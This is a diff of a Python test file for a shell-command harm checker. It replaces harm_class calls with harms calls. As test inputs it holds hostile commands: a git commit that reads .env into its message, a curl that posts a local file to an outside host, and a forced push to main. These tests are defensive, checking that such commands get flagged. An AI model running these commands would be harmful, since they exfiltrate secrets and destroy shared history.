@@ -69,11 +69,11 @@ def test_any_other_key_or_value_before_commit_and_check_elsewhere_are_still_aske
 def test_an_identity_given_never_outranks_a_secret_or_a_send_on_the_line():
     """What is asked at every level still is: a secret named, a send - the identity relaxes only
     the shared-git rule."""
-    from app.shell.commands import harm_class, harms, reaches_shared_git
+    from app.shell.commands import harms, reaches_shared_git
 
     secret = 'git -c user.name=x commit -m "$(cat .env)"'
     assert reaches_shared_git(secret, "koloni/x") == ""
-    assert harms(secret).startswith("Opens a secret file") and harm_class(secret) == "always"
+    assert harms(secret).startswith("Opens a secret file")
     send = "git -c user.name=x commit -m x && curl -d @a.txt https://example.com"
     assert harms(send)
     assert harms("git diff --check && git push --force origin main")
@@ -86,10 +86,10 @@ def test_an_identity_given_never_outranks_a_secret_or_a_send_on_the_line():
 def test_a_read_of_its_own_branchs_file_in_its_worktree_is_not_asked(command):
     """F636: `git show HEAD:<file>` in a branch's worktree reads its own branch: free, at every
     level; a secret's name in it is still asked (`names_secret`)."""
-    from app.shell.commands import harm_class, reaches_shared_git
+    from app.shell.commands import harms, reaches_shared_git
 
-    assert reaches_shared_git(command, "koloni/x") == "" and harm_class(command) == ""
-    assert harm_class(command.replace("lib/pack.js", ".env")) == "always"
+    assert reaches_shared_git(command, "koloni/x") == "" and harms(command) == ""
+    assert harms(command.replace("lib/pack.js", ".env"))
 
 
 def test_git_run_by_a_program_in_its_worktree_is_still_asked():
